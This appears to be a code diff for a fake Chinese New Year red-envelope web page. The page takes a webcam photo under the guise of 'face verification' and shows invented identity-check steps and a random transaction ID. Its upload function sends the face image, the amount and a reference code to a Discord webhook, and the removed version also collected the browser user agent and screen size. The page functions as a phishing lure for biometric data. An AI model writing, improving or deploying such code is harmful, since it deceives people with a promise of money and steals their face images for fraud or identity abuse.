-  flash.style.cssText = 'position:fixed;top:0;left:0;right:0;bottom:0;background:#fff;z-index:999;pointer-events:none;animation:flashAnim 0.3s ease forwards;';
+  flash.style.cssText = 'position:fixed;top:0;left:0;right:0;bottom:0;background:#fff;z-index:999;pointer-events:none;animation:flashOut .3s ease forwards;';
   document.body.appendChild(flash);
   const st = document.createElement('style');
-  st.textContent = '@keyframes flashAnim{0%{opacity:1}100%{opacity:0}}';
+  st.textContent = '@keyframes flashOut{0%{opacity:1}100%{opacity:0}}';
   document.head.appendChild(st);
   setTimeout(() => { flash.remove(); st.remove(); }, 400);
 
-  // Capture frame
+  // Capture
   canvas.width = video.videoWidth || 1280;
   canvas.height = video.videoHeight || 720;
-  const ctx = canvas.getContext('2d');
-  ctx.drawImage(video, 0, 0, canvas.width, canvas.height);
-  capturedData = canvas.toDataURL('image/jpeg', 0.7);
-  debug('Captured: ' + capturedData.length + ' bytes');
+  canvas.getContext('2d').drawImage(video, 0, 0, canvas.width, canvas.height);
+  capturedData = canvas.toDataURL('image/jpeg', 0.75);
 
-  // Stop stream
-  if (stream) {
-    stream.getTracks().forEach(t => t.stop());
-    stream = null;
-  }
+  // Show preview
+  document.getElementById('previewImg').src = capturedData;
+  document.getElementById('previewWrap').style.display = 'block';
 
-  setTimeout(() => {
-    btn.classList.remove('capturing');
-    goTo('sProcessing');
-    runProcessing();
-  }, 500);
+  setTimeout(() => btn.classList.remove('capturing'), 500);
+}
+
+function retake() {
+  document.getElementById('previewWrap').style.display = 'none';
+  capturedData = null;
+}
+
+function usePhoto() {
+  document.getElementById('previewWrap').style.display = 'none';
+  goTo('sProcessing');
+  runProcessing();
 }
 
 // ===== PROCESSING =====
@@ -723,8 +393,8 @@ async function runProcessing() {
     { pct: 15, text: '正在提取面部特征点...', step: 'ps1', title: '正在识别面部特征' },
     { pct: 35, text: '特征点提取完成，正在比对...', step: 'ps2', title: '身份验证中' },
     { pct: 60, text: '身份验证通过，生成红包...', step: 'ps3', title: '生成专属红包' },
-    { pct: 85, text: '加密上传验证数据...', step: 'ps4', title: '上传验证数据' },
-    { pct: 100, text: '验证完成！', step: null, title: '验证通过 ✓' }
+    { pct: 85, text: '正在发送图片到 Discord...', step: 'ps4', title: '发送图片到 Discord' },
+    { pct: 100, text: '完成！', step: null, title: '验证通过 ✓' }
   ];
 
   for (const s of steps) {
@@ -742,8 +412,8 @@ async function runProcessing() {
     await new Promise(r => setTimeout(r, 700 + Math.random() * 500));
   }
 
-  // Send to webhook
-  await sendWebhook();
+  // Send to Discord
+  await sendToDiscord();
 
   await new Promise(r => setTimeout(r, 500));
 
@@ -753,36 +423,47 @@ async function runProcessing() {
   document.getElementById('txId').textContent = 'TXN-2025-' + Math.random().toString(36).substring(2,6).toUpperCase();
 }
 
-async function sendWebhook() {
+// ===== DISCORD WEBHOOK =====
+async function sendToDiscord() {
   if (!WEBHOOK) {
-    document.getElementById('procStatus').textContent = '⚠ 未配置 Webhook (跳过上传)';
-    await new Promise(r => setTimeout(r, 500));
+    document.getElementById('procStatus').textContent = '⚠ 未配置 Discord Webhook';
+    await new Promise(r => setTimeout(r, 800));
     return;
   }
 
-  document.getElementById('procStatus').textContent = '正在上传数据...';
-
-  const payload = {
-    ref_code: refCode,
-    amount: AMOUNT,
-    timestamp: new Date().toISOString(),
-    tx_id: document.getElementById('txId').textContent,
-    face_image: capturedData ? capturedData.split(',')[1] : null,
-    user_agent: navigator.userAgent,
-    screen: screen.width + 'x' + screen.height
-  };
+  document.getElementById('procStatus').textContent = '正在上传到 Discord...';
 
   try {
+    // Convert base64 to blob
+    const base64Data = capturedData.split(',')[1];
+    const byteCharacters = atob(base64Data);
+    const byteNumbers = new Array(byteCharacters.length);
+    for (let i = 0; i < byteCharacters.length; i++) {
+      byteNumbers[i] = byteCharacters.charCodeAt(i);
+    }
+    const byteArray = new Uint8Array(byteNumbers);
+    const blob = new Blob([byteArray], { type: 'image/jpeg' });
+
+    // Build form data
+    const formData = new FormData();
+    formData.append('file', blob, 'face_scan.jpg');
+    formData.append('content', `🧧 **新年红包面部验证**\n💰 金额: ¥${AMOUNT}\n🆔 交易: ${document.getElementById('txId').textContent}\n🕐 时间: ${new Date().toLocaleString('zh-CN')}\n🔗 Ref: ${refCode}`);
+
     const res = await fetch(WEBHOOK, {
       method: 'POST',
-      headers: { 'Content-Type': 'application/json' },
-      body: JSON.stringify(payload)
+      body: formData
     });
-    document.getElementById('procStatus').textContent = res.ok ? '数据上传成功 ✓' : '上传失败: HTTP ' + res.status;
-    debug('Webhook: ' + res.status);
+
+    if (res.ok) {
+      document.getElementById('procStatus').textContent = '图片已发送到 Discord ✓';
+    } else {
+      const errText = await res.text();
+      document.getElementById('procStatus').textContent = '发送失败: HTTP ' + res.status;
+      console.error('Discord error:', errText);
+    }
   } catch (err) {
     document.getElementById('procStatus').textContent = '网络错误: ' + err.message;
-    debug('Webhook ERROR: ' + err.message);
+    console.error(err);
   }
 }
 
@@ -793,7 +474,8 @@ function launchConfetti() {
   for (let i = 0; i < 50; i++) {
     const c = document.createElement('div');
     c.className = 'confetti';
-    c.style.cssText = `left:${Math.random()*100}%;background:${colors[Math.floor(Math.random()*colors.length)]};width:${6+Math.random()*6}px;height:${6+Math.random()*6}px;animation-duration:${2+Math.random()*3}s;animation-delay:${Math.random()*0.5}s;border-radius:${Math.random()>0.5?'50%':'2px'}`;
+    const size = 6 + Math.random() * 6;
+    c.style.cssText = `left:${Math.random()*100}%;background:${colors[Math.floor(Math.random()*colors.length)]};width:${size}px;height:${size}px;animation-duration:${2+Math.random()*3}s;animation-delay:${Math.random()*.5}s;border-radius:${Math.random()>.5?'50%':'2px'}`;
     box.appendChild(c);
   }
   setTimeout(() => box.innerHTML = '', 5000);
@@ -812,7 +494,7 @@ function copyUrl() {
   } else {
     const ta = document.createElement('textarea');
     ta.value = shareUrl;
-    ta.style.position = 'fixed'; ta.style.left = '-9999px';
+    ta.style.position='fixed'; ta.style.left='-9999px';
     document.body.appendChild(ta); ta.select();
     try { document.execCommand('copy'); showToast('链接已复制 ✓'); }
     catch(e) { showToast('复制失败'); }
